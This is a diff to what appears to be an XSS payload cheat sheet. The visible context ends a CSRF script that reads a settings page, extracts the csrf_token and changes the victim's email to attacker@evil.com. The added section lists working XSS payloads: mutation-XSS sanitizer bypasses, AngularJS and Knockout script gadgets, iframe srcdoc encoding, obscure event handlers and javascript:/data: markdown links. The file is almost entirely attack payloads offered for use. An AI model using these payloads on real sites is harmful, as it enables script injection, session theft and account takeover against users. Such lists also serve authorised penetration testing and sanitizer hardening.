@@ -63,3 +63,30 @@ fetch('/settings').then(r=>r.text()).then(h=>{
   body:'email=attacker@evil.com&csrf_token='+t[1]});
 });
 </script>
+
+# ── Modern additions (2022-2026) ─────────────────────────────────────────────
+# mutation XSS (mXSS) — sanitizer output re-parsed differently by the browser
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<svg></p><style><a id="</style><img src=x onerror=alert(1)>">
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+# DOMPurify / sanitizer bypasses are version-specific — check the exact version first.
+
+# script-gadget / framework trust (sanitizer allows the tag, framework executes it)
+<div data-ng-app><div data-ng-csp>{{$eval.constructor('alert(1)')()}}</div></div>  # AngularJS
+<x data-bind="value:0,attr:{onload:'alert(1)'}">                                     # Knockout
+<xyz use:action>                                                                      # Svelte-style
+
+# iframe srcdoc double-encoding
+<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>
+
+# lesser-known event handlers / elements (WAF + sanitizer gaps)
+<xss id=x tabindex=1 onactivate=alert(1)></xss>
+<dialog open onclose=alert(1)><form method=dialog><button>x</button></form></dialog>
+<details ontoggle=alert(1) open></details>
+<style onload=alert(1)></style>
+
+# markdown / rich-text sinks (very common in modern apps)
+[a](javascript:alert(1))
+![x](javascript:alert(1))
+[a](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)
+<!-- see client_side.txt for DOM XSS sources/sinks, postMessage, DOM clobbering, CSPT -->
